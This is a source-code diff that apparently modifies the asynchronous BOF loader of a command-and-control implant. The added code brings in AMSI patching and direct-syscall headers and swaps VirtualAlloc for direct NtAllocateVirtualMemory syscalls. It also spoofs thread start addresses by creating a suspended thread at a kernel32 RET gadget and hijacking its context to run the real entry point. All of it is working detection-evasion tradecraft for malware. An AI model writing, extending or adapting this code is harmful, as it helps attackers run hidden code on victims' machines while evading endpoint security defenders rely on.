@@ -1,5 +1,8 @@
 #include "Boffer.h"
 #include "bof_loader.h"
+#include "AmsiPatch.h"
+#include "ProcLoader.h"
+#include "Syscalls.h"
 #include "utils.h"
 
 Boffer* g_AsyncBofManager = NULL;
@@ -111,35 +114,60 @@ DWORD WINAPI AsyncBofThreadProc(LPVOID lpParameter)
         ApiWin->ImpersonateLoggedOnUser(g_StoredToken);
     
     ctx->state = ASYNC_BOF_STATE_RUNNING;
-    
+
+    PropagateHwbpToCurrentThread();
+
     COF_HEADER* pHeader = (COF_HEADER*)ctx->coffFile;
     COF_SYMBOL* pSymbolTable = (COF_SYMBOL*)(ctx->coffFile + pHeader->PointerToSymbolTable);
-    
-    BOOL result = AllocateSections(ctx->coffFile, pHeader, ctx->mapSections);
+
+    BOOL result = AllocateSections(ctx->coffFile, pHeader, ctx->mapSections, &ctx->singleBase, &ctx->singleSize);
     if (!result) {
         ctx->state = ASYNC_BOF_STATE_FINISHED;
         tls_CurrentBofContext = NULL;
         return 1;
     }
-    
-    ctx->mapFunctions = (LPVOID*)ApiWin->VirtualAlloc(NULL, MAP_FUNCTIONS_SIZE, MEM_COMMIT | MEM_RESERVE | MEM_TOP_DOWN, PAGE_EXECUTE_READWRITE);
+
+    {
+        SIZE_T mfSize = MAP_FUNCTIONS_SIZE;
+        PVOID mfBase = (PVOID)((ULONG_PTR)ctx->singleBase + ctx->singleSize);
+        NTSTATUS mfSt = Sys_NtAllocateVirtualMemory(
+            (HANDLE)-1, &mfBase, 0, &mfSize,
+            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (NT_SUCCESS(mfSt)) {
+            ctx->mapFunctions = (LPVOID*)mfBase;
+            memset(ctx->mapFunctions, 0, MAP_FUNCTIONS_SIZE);
+        } else {
+            ctx->mapFunctions = (LPVOID*)ApiWin->LocalAlloc(LPTR, MAP_FUNCTIONS_SIZE);
+        }
+    }
     if (!ctx->mapFunctions) {
-        CleanupSections(ctx->mapSections, MAX_SECTIONS);
+        CleanupSections(ctx->singleBase, ctx->singleSize, ctx->mapSections, MAX_SECTIONS);
+        ctx->singleBase = NULL; ctx->singleSize = 0;
         ctx->state = ASYNC_BOF_STATE_FINISHED;
         tls_CurrentBofContext = NULL;
         return 1;
     }
-    
+
     result = ProcessRelocations(ctx->coffFile, pHeader, ctx->mapSections, pSymbolTable, ctx->mapFunctions);
     if (!result) {
-        ApiWin->VirtualFree(ctx->mapFunctions, 0, MEM_RELEASE);
+        PVOID mfPtr = ctx->mapFunctions;
+        SIZE_T mfSz = 0;
+        NTSTATUS mfFree = Sys_NtFreeVirtualMemory((HANDLE)-1, &mfPtr, &mfSz, MEM_RELEASE);
+        if (!NT_SUCCESS(mfFree))
+            ApiWin->LocalFree((HLOCAL)ctx->mapFunctions);
         ctx->mapFunctions = NULL;
-        CleanupSections(ctx->mapSections, MAX_SECTIONS);
+        CleanupSections(ctx->singleBase, ctx->singleSize, ctx->mapSections, MAX_SECTIONS);
+        ctx->singleBase = NULL; ctx->singleSize = 0;
         ctx->state = ASYNC_BOF_STATE_FINISHED;
         tls_CurrentBofContext = NULL;
         return 1;
     }
-    
+
+    ProtectSections(ctx->coffFile, pHeader, ctx->mapSections);
+
+    if (ApiNt->NtFlushInstructionCache)
+        ApiNt->NtFlushInstructionCache((HANDLE)-1, ctx->singleBase, (ULONG)ctx->singleSize);
+
     ApiWin->EnterCriticalSection(&ctx->outputLock);
     ctx->outputBuffer->Pack32(ctx->taskId);
     ctx->outputBuffer->Pack32(50);  // COMMAND_EXEC_BOF
@@ -147,18 +175,24 @@ DWORD WINAPI AsyncBofThreadProc(LPVOID lpParameter)
     ApiWin->LeaveCriticalSection(&ctx->outputLock);
 
     CHAR* entryFuncName = PrepareEntryName(ctx->entryName);
-    if (entryFuncName) { 
+    if (entryFuncName) {
         ExecuteProc(entryFuncName, ctx->args, ctx->argsSize, pSymbolTable, pHeader, ctx->mapSections);
         FreeFunctionName(entryFuncName);
     }
-    
+
     if (ctx->mapFunctions) {
-        ApiWin->VirtualFree(ctx->mapFunctions, 0, MEM_RELEASE);
+        memset(ctx->mapFunctions, 0, MAP_FUNCTIONS_SIZE);
+        PVOID mfPtr = ctx->mapFunctions;
+        SIZE_T mfSz = 0;
+        NTSTATUS mfFree = Sys_NtFreeVirtualMemory((HANDLE)-1, &mfPtr, &mfSz, MEM_RELEASE);
+        if (!NT_SUCCESS(mfFree))
+            ApiWin->LocalFree((HLOCAL)ctx->mapFunctions);
         ctx->mapFunctions = NULL;
     }
-    CleanupSections(ctx->mapSections, MAX_SECTIONS);
+    CleanupSections(ctx->singleBase, ctx->singleSize, ctx->mapSections, MAX_SECTIONS);
+    ctx->singleBase = NULL; ctx->singleSize = 0;
 
-    ApiWin->EnterCriticalSection(&ctx->outputLock); 
+    ApiWin->EnterCriticalSection(&ctx->outputLock);
     ctx->outputBuffer->Pack32(ctx->taskId);
     ctx->outputBuffer->Pack32(50);  // COMMAND_EXEC_BOF
     ctx->outputBuffer->Pack8(FALSE);
@@ -173,21 +207,71 @@ DWORD WINAPI AsyncBofThreadProc(LPVOID lpParameter)
     return 0;
 }
 
+// (H) Find a RET (0xC3) gadget in kernel32 for thread start address masking
+static PVOID FindRetGadget()
+{
+    HMODULE hK32 = GetModuleAddress(HASH_LIB_KERNEL32);
+    if (!hK32) return NULL;
+    PIMAGE_DOS_HEADER pDos = (PIMAGE_DOS_HEADER)hK32;
+    PIMAGE_NT_HEADERS pNt  = (PIMAGE_NT_HEADERS)((PBYTE)hK32 + pDos->e_lfanew);
+    PIMAGE_SECTION_HEADER pSec = IMAGE_FIRST_SECTION(pNt);
+    for (WORD i = 0; i < pNt->FileHeader.NumberOfSections; i++) {
+        if (pSec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+            PBYTE p = (PBYTE)hK32 + pSec[i].VirtualAddress;
+            for (DWORD j = 0; j < pSec[i].Misc.VirtualSize; j++) {
+                if (p[j] == 0xC3)
+                    return (PVOID)(p + j);
+            }
+        }
+    }
+    return NULL;
+}
+
 BOOL Boffer::StartAsyncBof(AsyncBofContext* ctx)
 {
     if (!ctx)
         return FALSE;
-    
+
     ApiWin->EnterCriticalSection(&this->managerLock);
-    
-    ctx->hThread = ApiWin->CreateThread(NULL, 0, AsyncBofThreadProc, ctx, 0, &ctx->threadId);
+
+    // (H) Create thread suspended with start address in kernel32 (a RET gadget),
+    //     then hijack its context to point to our actual entry before resuming.
+    PVOID retGadget = FindRetGadget();
+    if (retGadget) {
+        ctx->hThread = ApiWin->CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)retGadget, ctx, CREATE_SUSPENDED, &ctx->threadId);
+        if (ctx->hThread) {
+            typedef NTSTATUS (NTAPI* fnNtGetContextThread)(HANDLE, PCONTEXT);
+            typedef NTSTATUS (NTAPI* fnNtSetContextThread)(HANDLE, PCONTEXT);
+            fnNtGetContextThread pGetCtx = (fnNtGetContextThread)
+                GetSymbolAddress((HANDLE)SysModules->Ntdll, Djb2A((PUCHAR)"NtGetContextThread"));
+            fnNtSetContextThread pSetCtx = (fnNtSetContextThread)
+                GetSymbolAddress((HANDLE)SysModules->Ntdll, Djb2A((PUCHAR)"NtSetContextThread"));
+            if (pGetCtx && pSetCtx) {
+                CONTEXT tCtx = {};
+                tCtx.ContextFlags = CONTEXT_FULL;
+                pGetCtx(ctx->hThread, &tCtx);
+#ifdef _WIN64
+                tCtx.Rcx = (DWORD64)ctx;
+                tCtx.Rip = (DWORD64)AsyncBofThreadProc;
+#else
+                tCtx.Eip = (DWORD)AsyncBofThreadProc;
+                *(DWORD*)(tCtx.Esp + 4) = (DWORD)ctx;
+#endif
+                pSetCtx(ctx->hThread, &tCtx);
+            }
+            ApiWin->ResumeThread(ctx->hThread);
+        }
+    } else {
+        ctx->hThread = ApiWin->CreateThread(NULL, 0, AsyncBofThreadProc, ctx, 0, &ctx->threadId);
+    }
+
     if (!ctx->hThread) {
         ApiWin->LeaveCriticalSection(&this->managerLock);
         return FALSE;
     }
-    
+
     this->asyncBofs.push_back(ctx);
-    
+
     ApiWin->LeaveCriticalSection(&this->managerLock);
     return TRUE;
 }
@@ -311,11 +395,17 @@ void Boffer::CleanupBofContext(AsyncBofContext* ctx)
     }
     
     if (ctx->mapFunctions) {
-        ApiWin->VirtualFree(ctx->mapFunctions, 0, MEM_RELEASE);
+        memset(ctx->mapFunctions, 0, MAP_FUNCTIONS_SIZE);
+        PVOID mfPtr = ctx->mapFunctions;
+        SIZE_T mfSz = 0;
+        NTSTATUS mfFree = Sys_NtFreeVirtualMemory((HANDLE)-1, &mfPtr, &mfSz, MEM_RELEASE);
+        if (!NT_SUCCESS(mfFree))
+            ApiWin->LocalFree((HLOCAL)ctx->mapFunctions);
         ctx->mapFunctions = NULL;
     }
-    CleanupSections(ctx->mapSections, MAX_SECTIONS);
-    
+    CleanupSections(ctx->singleBase, ctx->singleSize, ctx->mapSections, MAX_SECTIONS);
+    ctx->singleBase = NULL; ctx->singleSize = 0;
+
     if (ctx->coffFile)
         MemFreeLocal((LPVOID*)&ctx->coffFile, ctx->coffFileSize);
     
@@ -361,4 +451,22 @@ void Boffer::SignalWakeup()
 {
     if (this->wakeupEvent)
         ApiWin->SetEvent(this->wakeupEvent);
+}
+
+BOOL Boffer::HasActiveBofs()
+{
+    BOOL active = FALSE;
+    if (ApiWin->TryEnterCriticalSection(&this->managerLock)) {
+        for (size_t i = 0; i < this->asyncBofs.size(); i++) {
+            ULONG st = this->asyncBofs[i]->state;
+            if (st == ASYNC_BOF_STATE_PENDING || st == ASYNC_BOF_STATE_RUNNING) {
+                active = TRUE;
+                break;
+            }
+        }
+        ApiWin->LeaveCriticalSection(&this->managerLock);
+    } else {
+        active = TRUE;
+    }
+    return active;
 }
